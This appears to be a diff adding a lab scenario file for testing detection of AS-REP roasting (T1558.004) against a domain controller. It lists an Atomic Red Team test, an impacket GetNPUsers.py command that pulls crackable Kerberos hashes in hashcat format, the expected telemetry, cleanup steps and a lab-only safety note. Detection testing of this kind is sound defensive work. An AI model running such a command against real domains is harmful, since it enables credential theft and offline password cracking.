@@ -1,0 +1,16 @@
+id: asrep-roasting
+name: "Asrep Roasting"
+mitre_techniques: [T1558.004]
+target: "dc01 / asrep.user"
+prerequisites: {attack_tier: high, detect_tier: basic}
+steps:
+  - {type: atomic, ref: "T1558.004", command: "Invoke-AtomicTest T1558.004"}
+  - {type: manual, ref: "impacket", command: "GetNPUsers.py corp.local/ -usersfile users.txt -dc-ip 10.10.30.5 -format hashcat"}
+expected_telemetry:
+  - "Wazuh placeholder: AS-REQ no preauth (4768)"
+  - "Zeek kerberos.log"
+  - "Sysmon EID 1/3 to dc01:88"
+cleanup:
+  - "Remove artifacts/implants created; rotate lab creds if dumped"
+  - "labctl reset --node <target> if state polluted"
+safety: "Isolated lab only. Runner dry-run by default; --execute requires LAB_CONFIRM=1."
